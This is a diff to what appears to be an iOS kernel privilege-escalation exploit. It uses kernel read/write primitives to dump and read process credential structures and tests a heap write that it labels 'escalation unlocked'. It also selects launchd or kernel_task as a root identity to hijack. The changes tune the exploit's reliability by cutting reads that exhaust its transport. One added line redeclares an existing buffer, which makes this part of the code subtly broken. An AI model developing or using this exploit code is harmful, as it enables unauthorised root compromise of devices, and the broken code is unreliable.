@@ -1552,22 +1552,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
 
     // A3: Dump ucred 0x60 bytes
     uint8_t myUcredWindow[0x60];
+    // v85: A3 ucred dump SKIPPED — costs 6 windows + 1 park = 7 F2-B ops.
+    // The uid/euid values are already in A2's chain; B3 does not need this.
+    uint8_t myUcredWindow[0x60];
     memset(myUcredWindow, 0, sizeof(myUcredWindow));
-    int myUcredStatus = KRWStatusInvalidArgument;
-    if ([self chainLooksLikeKernelPointer:myUcred]) {
-        myUcredStatus = krw_kreadbuf(myUcred, myUcredWindow, sizeof(myUcredWindow));
-        fprintf(stderr, "INTEGRAL A3: ucred dump (%d):\n", myUcredStatus);
-        for (int i = 0; i < 0x60; i += 8) {
-            uint64_t val = 0;
-            memcpy(&val, myUcredWindow + i, 8);
-            fprintf(stderr, "  +%02x: %016llx (lo=%u hi=%u)\n", i,
-                (unsigned long long)val,
-                (uint32_t)(val & 0xffffffffULL), (uint32_t)(val >> 32));
-            [self append:[NSString stringWithFormat:
-                @"A3 ucred+%#x=%#llx lo=%u hi=%u", i, val,
-                (uint32_t)(val & 0xffffffffULL), (uint32_t)(val >> 32)]];
-        }
-    }
+    [self append:@"A3 SKIP ucred dump elided (saves 7 ANE loads)"];
 
     // v76: A4 proc dump SKIPPED — it read 0x600 bytes linearly (96 KBULK
     // windows) for a diagnostic scan that nothing consumes.  v75 proved it
@@ -1597,20 +1586,9 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"A5 launchd ok=%d proc=%#llx proc_ro=%#llx ucred=%#llx",
         lResolved, lp, launchdProcRo, launchdUcred]];
 
-    // A5b: Dump launchd's ucred for comparison
-    uint8_t launchdUcredWindow[0x60];
-    memset(launchdUcredWindow, 0, sizeof(launchdUcredWindow));
-    if ([self chainLooksLikeKernelPointer:launchdUcred]) {
-        krw_kreadbuf(launchdUcred, launchdUcredWindow, sizeof(launchdUcredWindow));
-        fprintf(stderr, "INTEGRAL A5b: launchd ucred dump:\n");
-        for (int i = 0; i < 0x60; i += 8) {
-            uint64_t val = 0;
-            memcpy(&val, launchdUcredWindow + i, 8);
-            fprintf(stderr, "  +%02x: %016llx\n", i, (unsigned long long)val);
-            [self append:[NSString stringWithFormat:
-                @"A5b launchd_ucred+%#x=%#llx", i, val]];
-        }
-    }
+    // v85: A5b launchd ucred dump SKIPPED — costs 6 windows + 1 park = 7 F2-B ops.
+    // A5 already resolved launchdProcRo and launchdUcred which is all B2/B3 need.
+    [self append:@"A5b SKIP launchd ucred dump elided (saves 7 ANE loads)"];
 
     // v79: A6 SKIP — kernel_task chain walk killed 2/3 runs in v77b.
     // launchd (A5) provides the same uid=0 identity.
@@ -1708,10 +1686,18 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         // Restore original comm bytes
         if (hw == KRWStatusOK) krw_kwrite64_f2b(commAddr, origVal);
         heapWriteOK = (hw == KRWStatusOK && heapMatch);
+        // v85: distinguish ANE exhaustion from actual heap-write failure
+        NSString *b1bVerdict;
+        if (heapWriteOK) {
+            b1bVerdict = @"F2-B CAN WRITE HEAP — escalation unlocked";
+        } else if (hw != KRWStatusOK) {
+            b1bVerdict = [NSString stringWithFormat:
+                @"F2-B TRANSPORT FAILED (status=%d) — ANE exhausted, not a heap problem", hw];
+        } else {
+            b1bVerdict = @"F2-B heap write DID NOT LAND — readback mismatch";
+        }
         [self append:[NSString stringWithFormat:
-            @"B1b HEAP_WRITE_OK=%d — %@", heapWriteOK ? 1 : 0,
-            heapWriteOK ? @"F2-B CAN WRITE HEAP — escalation unlocked"
-                        : @"F2-B heap write FAILED"]];
+            @"B1b HEAP_WRITE_OK=%d — %@", heapWriteOK ? 1 : 0, b1bVerdict]];
     } else {
         [self append:@"B1b SKIP no proc pointer"];
     }
@@ -1722,12 +1708,12 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     if ([self chainLooksLikeKernelPointer:kernelProcRo] && kernelUID == 0) {
         targetProcRo = kernelProcRo;
         targetName = @"kernel_task(0)";
-    } else if ([self chainLooksLikeKernelPointer:launchdProcRo]) {
-        uint64_t launchdCredPtr = 0;
-        krw_kreadbuf(launchdProcRo + 0x30, &launchdCredPtr, sizeof(launchdCredPtr));
+    } else if ([self chainLooksLikeKernelPointer:launchdProcRo] &&
+               [self chainLooksLikeKernelPointer:launchdUcred]) {
+        // v85: reuse A5's already-resolved launchdUcred instead of re-reading
+        // launchdProcRo+0x30 and launchdCredPtr+0x18 — saves 2 reads + 2 parks.
         uint32_t launchdUID = UINT32_MAX;
-        if ([self chainLooksLikeKernelPointer:launchdCredPtr])
-            krw_kreadbuf(launchdCredPtr + 0x18, &launchdUID, sizeof(launchdUID));
+        krw_kreadbuf(launchdUcred + 0x18, &launchdUID, sizeof(launchdUID));
         if (launchdUID == 0) {
             targetProcRo = launchdProcRo;
             targetName = @"launchd(1)";
